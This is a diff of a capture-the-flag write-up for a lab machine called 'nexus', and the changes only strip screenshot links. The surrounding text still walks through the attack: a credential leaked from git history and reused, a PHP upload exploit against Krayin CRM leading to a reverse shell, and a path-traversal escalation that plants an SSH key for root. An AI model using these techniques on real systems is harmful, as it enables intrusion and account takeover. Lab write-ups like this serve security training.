@@ -61,8 +61,6 @@ Because the web server redirects to a hostname, add it to `/etc/hosts` so name r
 echo "10.129.234.54 nexus.htb" | sudo tee -a /etc/hosts
 ```
 
-![[Pasted image 20261017161513.png]]
-
 ### Web — nexus.htb
 
 Visiting the site presents a government-backed energy company page. Browsing to the **careers** section reveals a job posting for *"Operations Specialist – Customer Platforms."*
@@ -73,8 +71,6 @@ The posting lists two email addresses for document submission, which immediately
 - `j.matthew@nexus.htb`
 
 > These mails are worth noting — they come in handy for the Krayin login.
-
-![[Pasted image 20261017163053.png]]
 
 There is no other obvious functionality on the landing page, so we move on to subdomain / vhost discovery.
 
@@ -113,25 +109,17 @@ Two valid subdomains — add both to `/etc/hosts`:
 echo "10.129.234.54 nexus.htb git.nexus.htb billing.nexus.htb" | sudo tee -a /etc/hosts
 ```
 
-![[Pasted image 20261017162631.png]]
-
 ### Gitea enumeration — git.nexus.htb
 
 Browsing `git.nexus.htb` reveals a **Gitea** instance with publicly readable repositories.
 
-![[Pasted image 20261017162656.png]]
-
 Enumerating the repositories, we find a **`krayin-docker-setup`** repo that exposes a `.env` file.
-
-![[Pasted image 20261017162815.png]]
 
 The `.env` references the `billing.nexus.htb` domain, and crucially the Git **commit history** contains an earlier commit that leaks a **database password**. Always check commit history, not just the current file state — secrets are frequently "removed" in a later commit but remain in history.
 
 Two key findings:
 - **DB password:** `y27xb3ha!!74GbR`
 - **Subdomain:** `billing.nexus.htb`
-
-![[Pasted image 20261017162848.png]]
 
 ### Krayin CRM login — billing.nexus.htb
 
@@ -140,11 +128,7 @@ Two key findings:
 - **Email:** `j.matthew@nexus.htb`
 - **Password:** `y27xb3ha!!74GbR` (reused DB password)
 
-![[Pasted image 20261017163037.png]]
-
 The dashboard shows the version running is **Krayin v2.2.0**.
-
-![[Pasted image 20261017163358.png]]
 
 ### CVE-2026-38526 — Krayin unrestricted PHP upload → RCE
 
@@ -178,8 +162,6 @@ $port = 4455;           // attacker port
 **3. Upload via the email composer / TinyMCE "add file" option, intercepting with Burp.**
 Compose a new email, attach the file, and intercept the upload. In Burp, forward the request after renaming the uploaded file from `.png` to `.php` (the server fails to restrict the extension server-side).
 
-![[Pasted image 20261017170551.png]]
-
 **4. Start a listener and trigger the shell.**
 
 ```bash
@@ -200,8 +182,6 @@ Linux nexus 6.8.0-106-generic #106-Ubuntu SMP x86_64 GNU/Linux
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ```
 
-![[Pasted image 20261017214847.png]]
-
 ### Shell stabilization
 
 Upgrade the dumb shell to a fully interactive PTY:
@@ -219,8 +199,6 @@ export TERM=xterm
 ```
 
 Alternatively `script /dev/null -c /bin/bash` works too.
-
-![[Pasted image 20261017214832.png]]
 
 ### Lateral movement — www-data → jones (SSH)
 
@@ -261,10 +239,6 @@ The reuse holds — we now have an SSH session as `jones`.
 jones@nexus:~$ cat user.txt
 ```
 
-![[Pasted image 20261017215200.png]]
-![[Pasted image 20261017215305.png]]
-![[Pasted image 20261017215403.png]]
-
 ---
 
 ## Privilege Escalation
@@ -278,8 +252,6 @@ jones@nexus:~$ systemctl list-timers
 NEXT                         LEFT    UNIT                       ACTIVATES
 Thu 2026-03-05 18:02:00 UTC  1min    gitea-template-sync.timer  gitea-template-sync.service
 ```
-
-![[Pasted image 20261017220011.png]]
 
 ### Root cause — unsanitized `os.path.join()`
 
@@ -306,8 +278,6 @@ os.makedirs(os.path.dirname(target), exist_ok=True)
 
 The staging base is `/home/git/template-staging/<owner>/<repo>/`. To escape all the way to `/root/`, we need **5 levels of `..`**, after which we target `.ssh/authorized_keys` and drop in our own public key.
 
-![[Pasted image 20261017221501.png]]
-
 ### Exploitation — crafting raw git objects
 
 Git normally refuses to track paths containing `..` because of its internal `verify_path()` check. We bypass that entirely by writing **raw git objects** (blobs, trees, commit) directly into `.git/objects/`, constructing a tree whose entries encode the `..` traversal.
@@ -319,8 +289,6 @@ ssh-keygen -t ed25519 -f /tmp/.k -N ''
 ```
 
 **2. Log into Gitea as `jones`** (same reused password) and **create a new repository** named `rce`. Mark it as a **template** so the sync service will pick it up.
-
-![[Pasted image 20261017222151.png]]
 
 **3. Clone the repo and build the malicious objects:**
 
@@ -393,8 +361,6 @@ python3 /tmp/build.py
 
 git push -u origin main --force
 ```
-
-![[Pasted image 20261017222751.png]]
 
 **5. Wait for the timer to fire** (up to ~1–2 minutes) and watch the sync log confirm the traversal write:
 
